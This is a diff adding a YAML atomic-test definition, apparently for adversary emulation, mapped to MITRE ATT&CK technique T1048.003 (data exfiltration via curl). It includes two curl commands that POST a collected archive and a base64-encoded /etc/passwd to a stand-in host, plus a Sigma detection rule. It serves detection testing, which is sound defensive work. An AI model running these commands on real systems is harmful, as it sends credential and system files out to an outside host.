@@ -1,0 +1,41 @@
+id: "T1048.003_curl"
+name: "Linux Data Exfiltration via curl"
+tactic: "exfiltration"
+platform: "linux"
+description: "Exfiltrate data using curl HTTP POST requests"
+mitre_attack:
+  tactic: "Exfiltration"
+  tactic_id: "TA0010"
+  technique: "Exfiltration Over Alternative Protocol"
+  subtechnique: "Exfiltration Over Unencrypted Non-C2 Protocol"
+atomic_tests:
+  - name: "HTTP POST Exfiltration"
+    command: "curl -X POST -d @/tmp/collected_data.tar.gz http://198.51.100.10:8080/upload"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+  - name: "Base64 Encoded Exfiltration"
+    command: "base64 /etc/passwd | curl -X POST -d @- http://198.51.100.10:8080/data"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+detection:
+  sigma_rule: |
+    title: Curl Data Exfiltration
+    logsource:
+      category: process_creation
+      product: linux
+    detection:
+      selection:
+        Image|endswith: '/curl'
+        CommandLine|contains:
+          - '-X POST'
+          - '--data'
+      condition: selection
+  expected_logs:
+    - source: "auditd"
+      event_id: null
+      description: "Curl POST request with file data"
+risk_level: "High"
